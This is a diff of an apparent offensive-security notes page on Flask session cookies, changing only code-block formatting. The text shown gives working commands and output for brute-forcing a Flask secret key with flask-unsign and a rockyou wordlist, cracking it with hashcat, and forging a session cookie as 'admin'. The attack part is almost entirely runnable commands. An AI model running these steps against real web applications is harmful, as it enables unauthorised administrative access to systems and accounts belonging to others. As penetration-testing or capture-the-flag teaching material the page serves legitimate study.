@@ -310,7 +310,7 @@ pip install flask-unsign
 ```
 {% endcode %}
 
-<pre class="language-shell-session" data-overflow="wrap"><code class="lang-shell-session"><strong>$ flask-unsign --wordlist /list/rockyou.txt --unsign --cookie 'eyJsb2dnZWRfaW4iOnRydWUsInVzZXJuYW1lIjoiajByMmFuIn0.Yu6Z8A._RI4cQ2NSYW2epWYt-mR5cfkg0U' --no-literal-eval
+<pre class="language-shellscript" data-overflow="wrap"><code class="lang-shellscript"><strong>$ flask-unsign --wordlist /list/rockyou.txt --unsign --cookie 'eyJsb2dnZWRfaW4iOnRydWUsInVzZXJuYW1lIjoiajByMmFuIn0.Yu6Z8A._RI4cQ2NSYW2epWYt-mR5cfkg0U' --no-literal-eval
 </strong>[*] Session decodes to: {'logged_in': True, 'username': 'j0r2an'}
 [*] Starting brute-forcer with 8 threads..
 [+] Found secret key after 17152 attempts
@@ -319,7 +319,7 @@ b'secret123'
 
 You can also speed this up significantly using [#hashcat](../../cryptography/hashing/cracking-hashes.md#hashcat "mention"), as can crack and even automatically detect Flask Session Cookies.&#x20;
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ hashcat eyJsb2dnZWRfaW4iOmZhbHNlfQ.XD88aw.AhuKIwFPpzGDFLVbTcsmgEJu-s4 /list/rockyou.txt 
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ hashcat eyJsb2dnZWRfaW4iOmZhbHNlfQ.XD88aw.AhuKIwFPpzGDFLVbTcsmgEJu-s4 /list/rockyou.txt 
 </strong>...
 29100 | Flask Session Cookie ($salt.$salt.$pass) | Network Protocol
 
@@ -332,7 +332,7 @@ Note that I have not always had successful results with hashcat. If you run into
 
 ### Forging Session
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ flask-unsign --sign --cookie "{'logged_in': True, 'username': 'admin'}" --secret 'secret123'
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ flask-unsign --sign --cookie "{'logged_in': True, 'username': 'admin'}" --secret 'secret123'
 </strong>eyJsb2dnZWRfaW4iOnRydWUsInVzZXJuYW1lIjoiYWRtaW4ifQ.YvlBnA.yo-Ef_eiy_aeDBgBK-cQdcu-nRw
 </code></pre>
 
